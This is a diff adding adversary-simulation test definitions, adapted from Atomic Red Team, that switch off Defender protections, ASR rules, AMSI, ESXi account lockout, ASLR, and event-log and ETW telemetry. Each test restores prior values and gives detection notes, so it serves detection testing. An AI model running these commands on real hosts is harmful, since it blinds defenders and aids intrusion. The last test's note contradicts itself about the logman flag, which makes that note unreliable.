+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\MpEngine"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "MpEnablePus" -Value 0 -Type DWord
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender Security Center\App and Browser protection"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "DisallowExploitProtectionOverride" -Value 0 -Type DWord
+        $k = "HKLM:\SOFTWARE\Microsoft\Windows Defender\Features"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "TamperProtection" -Value 0 -Type DWord
+        $k = "HKLM:\SOFTWARE\Microsoft\Windows Defender\Spynet"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "SubmitSamplesConsent" -Value 0 -Type DWord
+        $k = "HKLM:\SOFTWARE\Microsoft\Windows Defender"; if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }; Set-ItemProperty $k -Name "PUAProtection" -Value 0 -Type DWord
+        if ((Get-ItemProperty "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender").DisableAntiSpyware -ne 1) { Write-Error "the values were not written"; exit 1 }
+    success_criteria: 'The registry write succeeds: Every value is written.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts.
+      false_positives: Administrators or management tools changing Defender settings; Group Policy or Intune changes
+        appear as 5007 too.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: efba781e-74ce-466b-85d6-6c208a5a43ec
+    name: ESXi account lockout turned off with PowerCLI
+    description: Connects to an ESXi host with VMware PowerCLI and sets Security.AccountLockFailures to 0, so password
+      guessing never locks the account. Set --arg vm_host=<host>, --arg vm_user=<user> and the password in SIMTEST_ESXI_PASSWORD.
+    source:
+      type: art
+      art_guid: 091a6290-cd29-41cb-81ea-b12f133c66cb
+      art_name: ESXi - Disable Account Lockout Policy via PowerCLI
+      changes: The password comes from SIMTEST_ESXI_PASSWORD instead of an input with a default; the previous value
+        is recorded and put back (ART has no cleanup); skipped until vm_host is set; success reads the value back.
+    platforms:
+      - linux
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      vm_host:
+        description: ESXi host. Required.
+        type: string
+        default: ''
+      vm_user:
+        description: ESXi account.
+        type: string
+        default: root
+    dependencies:
+      - check: if ((Get-Module -ListAvailable VMware.PowerCLI) -and "#{vm_host}" -and $env:SIMTEST_ESXI_PASSWORD)
+          { exit 0 } else { exit 1 }
+        shell: powershell
+        install: Install-Module -Name VMware.PowerCLI -Scope CurrentUser -Force
+        description: VMware PowerCLI is installed, vm_host is set and SIMTEST_ESXI_PASSWORD holds the password
+    execute:
+      shell: powershell
+      command: |
+        Set-PowerCLIConfiguration -InvalidCertificateAction Ignore -ParticipateInCEIP:$false -Confirm:$false | Out-Null
+        Connect-VIServer -Server "#{vm_host}" -User "#{vm_user}" -Password $env:SIMTEST_ESXI_PASSWORD -ErrorAction Stop | Out-Null
+        $s = Get-AdvancedSetting -Entity "#{vm_host}" -Name "Security.AccountLockFailures"
+        Set-Content -Path "$env:TEMP\simtest-esxi-lock.txt" -Value $s.Value
+        $s | Set-AdvancedSetting -Value 0 -Confirm:$false | Out-Null
+        if ((Get-AdvancedSetting -Entity "#{vm_host}" -Name "Security.AccountLockFailures").Value -ne 0) { Write-Error "the setting was not changed"; exit 1 }
+        Disconnect-VIServer -Confirm:$false
+    success_criteria: Security.AccountLockFailures reads 0.
+    cleanup:
+      shell: powershell
+      command: |
+        if (-not (Test-Path "$env:TEMP\simtest-esxi-lock.txt")) { exit 0 }
+        Connect-VIServer -Server "#{vm_host}" -User "#{vm_user}" -Password $env:SIMTEST_ESXI_PASSWORD -ErrorAction Stop | Out-Null
+        Get-AdvancedSetting -Entity "#{vm_host}" -Name "Security.AccountLockFailures" | Set-AdvancedSetting -Value ([int](Get-Content "$env:TEMP\simtest-esxi-lock.txt")) -Confirm:$false | Out-Null
+        Disconnect-VIServer -Confirm:$false
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-esxi-lock.txt")) { exit 0 }
+        Connect-VIServer -Server "#{vm_host}" -User "#{vm_user}" -Password $env:SIMTEST_ESXI_PASSWORD -ErrorAction Stop | Out-Null
+        $ok = ((Get-AdvancedSetting -Entity "#{vm_host}" -Name "Security.AccountLockFailures").Value -eq [int](Get-Content "$env:TEMP\simtest-esxi-lock.txt"))
+        Disconnect-VIServer -Confirm:$false
+        if ($ok) { Remove-Item "$env:TEMP\simtest-esxi-lock.txt" -Force; exit 0 } else { exit 1 }
+    analyst_notes:
+      triage: ESXi hostd.log and vCenter events for advanced setting changes to Security.AccountLockFailures.
+      false_positives: Virtualisation admins.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: f3d76503-64b3-46f6-86d0-c98f2432ed4b
+    name: Defender ASR rules deleted from the Intune policy key
+    description: Deletes the ASRRules value that Intune writes under the Defender Policy Manager key, removing attack
+      surface reduction rules. If the value does not exist, the test first creates it with one rule so there is something
+      to delete.
+    source:
+      type: art
+      art_guid: eea0a6c2-84e9-4e8c-a242-ac585d28d0d1
+      art_name: Delete Microsoft Defender ASR Rules - InTune
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); ART's check for an existing value tests for a subkey instead, so it always
+        created a value before deleting it; the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    registry:
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Policy Manager
+        value: ASRRules
+    execute:
+      shell: powershell
+      command: |
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Policy Manager"
+        if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }
+        if ($null -eq (Get-ItemProperty $k).ASRRules) { New-ItemProperty -Path $k -Name ASRRules -PropertyType String -Value "36190899-1602-49e8-8b27-eb1d0a1ce869=1" -Force | Out-Null }
+        Remove-ItemProperty -Path $k -Name ASRRules
+        if ($null -ne (Get-ItemProperty $k).ASRRules) { Write-Error "ASRRules is still there"; exit 1 }
+    success_criteria: The ASRRules value no longer exists.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. Deletion of ASR policy values (Sysmon 12/13).
+      false_positives: Intune policy changes.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: b3b136e6-aaa9-4fce-b2d9-8db0b1bee0fb
+    name: Defender ASR rule deleted from the Group Policy key
+    description: Writes an ASR rule value under the Group Policy ASR Rules key and deletes it, as attackers remove
+      ASR rules set by Group Policy.
+    source:
+      type: art
+      art_guid: 0e7b8a4b-2ca5-4743-a9f9-96051abb6e50
+      art_name: Delete Microsoft Defender ASR Rules - GPO
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    registry:
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Windows Defender Exploit Guard\ASR\Rules
+        value: 36190899-1602-49e8-8b27-eb1d0a1ce869
+    execute:
+      shell: powershell
+      command: |
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Windows Defender Exploit Guard\ASR\Rules"
+        if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }
+        New-ItemProperty -Path $k -Name "36190899-1602-49e8-8b27-eb1d0a1ce869" -PropertyType String -Value "1" -Force | Out-Null
+        Remove-ItemProperty -Path $k -Name "36190899-1602-49e8-8b27-eb1d0a1ce869"
+        if ($null -ne (Get-ItemProperty $k)."36190899-1602-49e8-8b27-eb1d0a1ce869") { Write-Error "the rule value is still there"; exit 1 }
+    success_criteria: The ASR rule value no longer exists.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. Deletion of values under Exploit Guard\ASR\Rules.
+      false_positives: Group Policy changes.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: deea1dd2-725f-451e-b88f-63868f6c08f8
+    name: AMSI turned off for Windows Script Host (AmsiEnable = 0)
+    description: Sets AmsiEnable to 0 under the user's Windows Script Host settings, so VBScript and JScript run by
+      wscript and cscript are no longer scanned by AMSI.
+    source:
+      type: art
+      art_guid: 728eca7b-0444-4f6f-ac36-437e3d751dc0
+      art_name: AMSI Bypass - Create AMSIEnable Reg Key
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); ART's cleanup deletes the whole Settings key, which removes the user's
+        other Windows Script Host settings; the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    registry:
+      - key: HKCU\Software\Microsoft\Windows Script\Settings
+        value: AmsiEnable
+    execute:
+      shell: powershell
+      command: |
+        $k = "HKCU:\Software\Microsoft\Windows Script\Settings"
+        New-Item -Path $k -Force | Out-Null
+        New-ItemProperty -Path $k -Name "AmsiEnable" -Value 0 -PropertyType DWORD -Force | Out-Null
+        if ((Get-ItemProperty $k).AmsiEnable -ne 0) { Write-Error "the value was not written"; exit 1 }
+    success_criteria: 'The registry write succeeds: AmsiEnable is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Writes of AmsiEnable under Windows Script\Settings (Sysmon 13).
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: acf21e6b-bce9-4b08-8f78-cbf73beaf3e1
+    name: Application event log autologger session turned off (reg.exe)
+    description: Sets Start to 0 for the EventLog-Application autologger session, so the Application log stops receiving
+      events after the next reboot.
+    source:
+      type: art
+      art_guid: 653c6e17-14a2-4849-851d-f1c0cc8ea9ab
+      art_name: Disable EventLog-Application Auto Logger Session Via Registry - Cmd
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application
+        value: Start
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKLM\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application" /v "Start" /t REG_DWORD /d "0" /f || exit /b 1
+    success_criteria: 'The registry write succeeds: Start is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes that turn ETW providers, autologger sessions or event channels off (Sysmon 13); telemetry
+        from the affected provider stopping.
+      false_positives: Performance tuning by administrators; rare.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: a9b28955-cd5a-4b6d-a0db-b08b79486c67
+    name: Application event log autologger session turned off (PowerShell)
+    description: Same as the reg.exe version, written with New-ItemProperty.
+    source:
+      type: art
+      art_guid: da86f239-9bd3-4e85-92ed-4a94ef111a1c
+      art_name: Disable EventLog-Application Auto Logger Session Via Registry - PowerShell
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application
+        value: Start
+    execute:
+      shell: powershell
+      command: |
+        New-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application" -Name Start -Value 0 -PropertyType DWord -Force | Out-Null
+        if ((Get-ItemProperty "HKLM:\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application").Start -ne 0) { Write-Error "the value was not written"; exit 1 }
+    success_criteria: 'The registry write succeeds: Start is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes that turn ETW providers, autologger sessions or event channels off (Sysmon 13); telemetry
+        from the affected provider stopping.
+      false_positives: Performance tuning by administrators; rare.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 2749db71-e49b-4228-88c0-9acb697d68ce
+    name: PowerShell ETW provider removed from the Application autologger (reg.exe)
+    description: Sets Enabled to 0 for one provider (the PowerShell provider by default) inside the EventLog-Application
+      autologger session, so its events stop reaching the Application log after the next reboot.
+    source:
+      type: art
+      art_guid: 1cac9b54-810e-495c-8aac-989e0076583b
+      art_name: Disable EventLog-Application ETW Provider Via Registry - Cmd
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the provider GUID is fixed rather than an input, so the runner knows exactly
+        what to restore; the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application\{B6D775EF-1436-4FE6-BAD3-9E436319E218}
+        value: Enabled
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKLM\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application\{B6D775EF-1436-4FE6-BAD3-9E436319E218}" /v "Enabled" /t REG_DWORD /d "0" /f || exit /b 1
+    success_criteria: 'The registry write succeeds: Enabled is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes that turn ETW providers, autologger sessions or event channels off (Sysmon 13); telemetry
+        from the affected provider stopping.
+      false_positives: Performance tuning by administrators; rare.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 8cdedbac-60f0-4564-86b2-4d0d4d5ef858
+    name: PowerShell ETW provider removed from the Application autologger (PowerShell)
+    description: Same as the reg.exe version, written with New-ItemProperty.
+    source:
+      type: art
+      art_guid: 8f907648-1ebf-4276-b0f0-e2678ca474f0
+      art_name: Disable EventLog-Application ETW Provider Via Registry - PowerShell
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the provider GUID is fixed rather than an input; the exit code of each
+        write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application\{B6D775EF-1436-4FE6-BAD3-9E436319E218}
+        value: Enabled
+    execute:
+      shell: powershell
+      command: |
+        New-ItemProperty -Path "HKLM:\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application\{B6D775EF-1436-4FE6-BAD3-9E436319E218}" -Name Enabled -Value 0 -PropertyType DWord -Force | Out-Null
+        if ((Get-ItemProperty "HKLM:\System\CurrentControlSet\Control\WMI\Autologger\EventLog-Application\{B6D775EF-1436-4FE6-BAD3-9E436319E218}").Enabled -ne 0) { Write-Error "the value was not written"; exit 1 }
+    success_criteria: 'The registry write succeeds: Enabled is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes that turn ETW providers, autologger sessions or event channels off (Sysmon 13); telemetry
+        from the affected provider stopping.
+      false_positives: Performance tuning by administrators; rare.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 0a835952-b771-42f7-abb7-7f817a552f57
+    name: ASLR turned off with sysctl
+    description: Turns off address space layout randomisation with sysctl kernel.randomize_va_space=0, which makes
+      memory-corruption exploits reliable.
+    source:
+      type: art
+      art_guid: ac333fe1-ce2b-400b-a117-538634427439
+      art_name: Disable ASLR Via sysctl parameters - Linux
+      changes: The previous value is recorded and put back (ART always sets 2); success and cleanup read the value
+        back.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: bash
+      command: |
+        umask 077
+        sysctl -n kernel.randomize_va_space > /var/tmp/simtest-aslr || exit 1
+        sysctl -w kernel.randomize_va_space=0 || exit 1
+        [ "$(sysctl -n kernel.randomize_va_space)" = 0 ] || exit 1
+    success_criteria: kernel.randomize_va_space reads 0.
+    cleanup:
+      shell: bash
+      command: '[ -f /var/tmp/simtest-aslr ] && sysctl -w kernel.randomize_va_space="$(cat /var/tmp/simtest-aslr)";
+        true'
+      verify: |
+        [ -f /var/tmp/simtest-aslr ] || exit 0
+        [ "$(sysctl -n kernel.randomize_va_space)" = "$(cat /var/tmp/simtest-aslr)" ] && rm -f /var/tmp/simtest-aslr
+    analyst_notes:
+      triage: sysctl writes to kernel.randomize_va_space (auditd watch on /proc/sys/kernel).
+      false_positives: Debugging and some performance testing.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 6c6eca2f-496f-4e27-a266-c0419a1f33de
+    name: Audit configuration files changed (Linux)
+    description: Appends a comment line to the audit dispatcher, auditd and libaudit configuration files, as attackers
+      do when weakening audit settings. The line is only a comment, so behaviour does not change.
+    source:
+      type: art
+      art_guid: 212cfbcf-4770-4980-bc21-303e37abd0e3
+      art_name: Auditing Configuration Changes on Linux Host
+      changes: Each file is backed up first and restored byte for byte afterwards (ART deletes the last line or the
+        marker text, which can remove a real line if the file changed); files that do not exist are skipped instead
+        of failing; success checks the marker line was written.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      audisp_config_file_name:
+        description: Audit dispatcher configuration file.
+        type: string
+        default: audispd.conf
+      auditd_config_file_name:
+        description: auditd configuration file.
+        type: string
+        default: auditd.conf
+      libaudit_config_file_name:
+        description: libaudit configuration file.
+        type: string
+        default: libaudit.conf
+    execute:
+      shell: bash
+      command: |
+        umask 077
+        B=/var/tmp/simtest-cfgbak-auditcfg
+        rm -rf "$B"; mkdir -p "$B" || exit 1
+        for f in /etc/audisp/#{audisp_config_file_name} /etc/#{auditd_config_file_name} /etc/audit/#{auditd_config_file_name} /etc/#{libaudit_config_file_name}; do [ -f "$f" ] && cp -p "$f" "$B/$(echo "$f" | tr / _)" && echo "$f" >> "$B/saved"; done
+        [ -s "$B/saved" ] || { echo "none of the files exist" >&2; exit 1; }
+        while read -r f; do echo "#simtest_t1685_audit" >> "$f" || exit 1; done < "$B/saved"
+        while read -r f; do grep -q "#simtest_t1685_audit" "$f" || exit 1; done < "$B/saved"
+    success_criteria: Each existing audit configuration file ends with the marker line.
+    cleanup:
+      shell: bash
+      command: |
+        B=/var/tmp/simtest-cfgbak-auditcfg
+        [ -f "$B/saved" ] || exit 0
+        while read -r f; do cp -p "$B/$(echo "$f" | tr / _)" "$f"; done < "$B/saved"
+      verify: |
+        B=/var/tmp/simtest-cfgbak-auditcfg
+        [ -f "$B/saved" ] || exit 0
+        while read -r f; do cmp -s "$B/$(echo "$f" | tr / _)" "$f" || exit 1; done < "$B/saved"
+        rm -rf "$B"
+    analyst_notes:
+      triage: Writes to audit or logging configuration files (auditd file watches on /etc/audit, /etc/rsyslog*, /etc/syslog-ng;
+        file integrity monitoring).
+      false_positives: Configuration management and package upgrades.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: d3d50cc5-2f98-4c17-9c8f-2c45c75c1d0e
+    name: Audit configuration file changed (FreeBSD-style)
+    description: Appends a comment line to /etc/security/audit_event. The line is only a comment.
+    source:
+      type: art
+      art_guid: cedaf7e7-28ee-42ab-ba13-456abd35d1bd
+      art_name: Auditing Configuration Changes on FreeBSD Host
+      changes: Each file is backed up first and restored byte for byte afterwards (ART deletes the last line or the
+        marker text, which can remove a real line if the file changed); files that do not exist are skipped instead
+        of failing; success checks the marker line was written.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      auditd_config_file_name:
+        description: File under /etc/security.
+        type: string
+        default: audit_event
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        B=/var/tmp/simtest-cfgbak-auditcfg-bsd
+        rm -rf "$B"; mkdir -p "$B" || exit 1
+        for f in /etc/security/#{auditd_config_file_name}; do [ -f "$f" ] && cp -p "$f" "$B/$(echo "$f" | tr / _)" && echo "$f" >> "$B/saved"; done
+        [ -s "$B/saved" ] || { echo "none of the files exist" >&2; exit 1; }
+        echo "#simtest_t1685_audit" >> /etc/security/#{auditd_config_file_name} || exit 1
+        grep -q "#simtest_t1685_audit" /etc/security/#{auditd_config_file_name} || exit 1
+    success_criteria: The file ends with the marker line.
+    cleanup:
+      shell: sh
+      command: |
+        B=/var/tmp/simtest-cfgbak-auditcfg-bsd
+        [ -f "$B/saved" ] || exit 0
+        while read -r f; do cp -p "$B/$(echo "$f" | tr / _)" "$f"; done < "$B/saved"
+      verify: |
+        B=/var/tmp/simtest-cfgbak-auditcfg-bsd
+        [ -f "$B/saved" ] || exit 0
+        while read -r f; do cmp -s "$B/$(echo "$f" | tr / _)" "$f" || exit 1; done < "$B/saved"
+        rm -rf "$B"
+    analyst_notes:
+      triage: Writes to audit or logging configuration files (auditd file watches on /etc/audit, /etc/rsyslog*, /etc/syslog-ng;
+        file integrity monitoring).
+      false_positives: Configuration management and package upgrades.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 21e80efd-d788-4602-8821-08020de66001
+    name: Syslog configuration files changed (Linux)
+    description: Appends a comment line to whichever of syslog.conf, rsyslog.conf and syslog-ng.conf exist, as attackers
+      do when changing where logs go. The line is only a comment.
+    source:
+      type: art
+      art_guid: 7d40bc58-94c7-4fbb-88d9-ebce9fcdb60c
+      art_name: Logging Configuration Changes on Linux Host
+      changes: Each file is backed up first and restored byte for byte afterwards (ART deletes the last line or the
+        marker text, which can remove a real line if the file changed); files that do not exist are skipped instead
+        of failing; success checks the marker line was written.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      syslog_config_file_name:
+        description: syslog configuration file.
+        type: string
+        default: syslog.conf
+      rsyslog_config_file_name:
+        description: rsyslog configuration file.
+        type: string
+        default: rsyslog.conf
+      syslog_ng_config_file_name:
+        description: syslog-ng configuration file.
+        type: string
+        default: syslog-ng.conf
+    execute:
+      shell: bash
+      command: |
+        umask 077
+        B=/var/tmp/simtest-cfgbak-syslogcfg
+        rm -rf "$B"; mkdir -p "$B" || exit 1
+        for f in /etc/#{syslog_config_file_name} /etc/#{rsyslog_config_file_name} /etc/syslog-ng/#{syslog_ng_config_file_name}; do [ -f "$f" ] && cp -p "$f" "$B/$(echo "$f" | tr / _)" && echo "$f" >> "$B/saved"; done
+        [ -s "$B/saved" ] || { echo "none of the files exist" >&2; exit 1; }
+        while read -r f; do echo "#simtest_t1685_syslog" >> "$f" || exit 1; done < "$B/saved"
+        while read -r f; do grep -q "#simtest_t1685_syslog" "$f" || exit 1; done < "$B/saved"
+    success_criteria: Each existing syslog configuration file ends with the marker line.
+    cleanup:
+      shell: bash
+      command: |
+        B=/var/tmp/simtest-cfgbak-syslogcfg
+        [ -f "$B/saved" ] || exit 0
+        while read -r f; do cp -p "$B/$(echo "$f" | tr / _)" "$f"; done < "$B/saved"
+      verify: |
+        B=/var/tmp/simtest-cfgbak-syslogcfg
+        [ -f "$B/saved" ] || exit 0
+        while read -r f; do cmp -s "$B/$(echo "$f" | tr / _)" "$f" || exit 1; done < "$B/saved"
+        rm -rf "$B"
+    analyst_notes:
+      triage: Writes to audit or logging configuration files (auditd file watches on /etc/audit, /etc/rsyslog*, /etc/syslog-ng;
+        file integrity monitoring).
+      false_positives: Configuration management and package upgrades.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: e794e109-9d00-4590-811f-87dae46c8cdf
+    name: Syslog configuration file changed (FreeBSD-style)
+    description: Appends a comment line to /etc/syslog.conf. The line is only a comment.
+    source:
+      type: art
+      art_guid: 6b8ca3ab-5980-4321-80c3-bcd77c8daed8
+      art_name: Logging Configuration Changes on FreeBSD Host
+      changes: Each file is backed up first and restored byte for byte afterwards (ART deletes the last line or the
+        marker text, which can remove a real line if the file changed); files that do not exist are skipped instead
+        of failing; success checks the marker line was written.
+    platforms:
+      - linux
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      syslog_config_file_name:
+        description: syslog configuration file.
+        type: string
+        default: syslog.conf
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        B=/var/tmp/simtest-cfgbak-syslogcfg-bsd
+        rm -rf "$B"; mkdir -p "$B" || exit 1
+        for f in /etc/#{syslog_config_file_name}; do [ -f "$f" ] && cp -p "$f" "$B/$(echo "$f" | tr / _)" && echo "$f" >> "$B/saved"; done
+        [ -s "$B/saved" ] || { echo "none of the files exist" >&2; exit 1; }
+        echo "#simtest_t1685_syslog" >> /etc/#{syslog_config_file_name} || exit 1
+        grep -q "#simtest_t1685_syslog" /etc/#{syslog_config_file_name} || exit 1
+    success_criteria: The file ends with the marker line.
+    cleanup:
+      shell: sh
+      command: |
+        B=/var/tmp/simtest-cfgbak-syslogcfg-bsd
+        [ -f "$B/saved" ] || exit 0
+        while read -r f; do cp -p "$B/$(echo "$f" | tr / _)" "$f"; done < "$B/saved"
+      verify: |
+        B=/var/tmp/simtest-cfgbak-syslogcfg-bsd
+        [ -f "$B/saved" ] || exit 0
+        while read -r f; do cmp -s "$B/$(echo "$f" | tr / _)" "$f" || exit 1; done < "$B/saved"
+        rm -rf "$B"
+    analyst_notes:
+      triage: Writes to audit or logging configuration files (auditd file watches on /etc/audit, /etc/rsyslog*, /etc/syslog-ng;
+        file integrity monitoring).
+      false_positives: Configuration management and package upgrades.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: f4164ad0-2bea-4e6d-ac4b-3cdca3aa1d19
+    name: PowerShell ETW provider removed from the live Application trace session
+    description: Uses PsExec to run logman as SYSTEM and remove the PowerShell provider from the running EventLog-Application
+      trace session, so PowerShell events stop reaching the Application log immediately.
+    source:
+      type: art
+      art_guid: 6f118276-121d-4c09-bb58-a8fb4a72ee84
+      art_name: Disable Powershell ETW Provider - Windows
+      changes: PsExec comes from the hash-pinned manifest; ART's command passes --p, which logman does not accept,
+        so the provider was never removed; this version uses --p as logman documents for removing a provider; success
+        checks the provider is gone from the session; cleanup adds it back and checks it.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      session:
+        description: ETW session.
+        type: string
+        default: EventLog-Application
+      provider:
+        description: Provider to remove.
+        type: string
+        default: Microsoft-Windows-Powershell
+    dependencies:
+      - tool: psexec
+    execute:
+      shell: powershell
+      command: |
+        cmd /c "#{tool:psexec}" -accepteula -i -s cmd.exe /c logman update trace "#{session}" --p "#{provider}" -ets
+        Start-Sleep -Seconds 2
+        if ((logman query "#{session}" -ets) -match [regex]::Escape("#{provider}")) { Write-Error "the provider is still in the session"; exit 1 }
+    success_criteria: The provider no longer appears in logman query for the session.
